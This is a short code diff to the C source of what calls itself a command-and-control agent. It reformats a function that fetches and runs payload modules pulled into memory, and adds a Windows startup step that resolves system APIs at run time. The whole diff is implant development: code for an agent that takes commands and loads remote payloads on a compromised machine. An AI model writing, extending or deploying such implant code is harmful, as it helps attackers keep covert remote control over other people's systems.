@@ -632,9 +632,9 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
   uint8_t *obj = NULL;
   size_t obj_len = 0;
   char fetch_err[128] = {0};
-  c2_status st = c2_module_cache_fetch(s, mem, file, checksum,
-                                       c2_fetch_payload, &obj, &obj_len,
-                                       fetch_err, sizeof(fetch_err));
+  c2_status st =
+      c2_module_cache_fetch(s, mem, file, checksum, c2_fetch_payload, &obj,
+                            &obj_len, fetch_err, sizeof(fetch_err));
   if (st != C2_OK) {
     TRACE("[agent] custom_module: fetch %s failed: %d\n", file, st);
     char msg[192];
@@ -777,6 +777,12 @@ static void dispatch(const c2_msgtun *m, c2_agent_session *s, c2_memfile *mem,
 
 static int agent_run(void) {
   TRACE("[agent] start\n");
+#ifdef C2_PLATFORM_WINDOWS
+  if (c2_win_api_init() != 0) {
+    TRACE("[agent] windows api resolve failed\n");
+    return 1;
+  }
+#endif
   c2_crypto_backend *be = c2_crypto_open();
   if (be == NULL) {
     TRACE("[agent] no crypto backend\n");
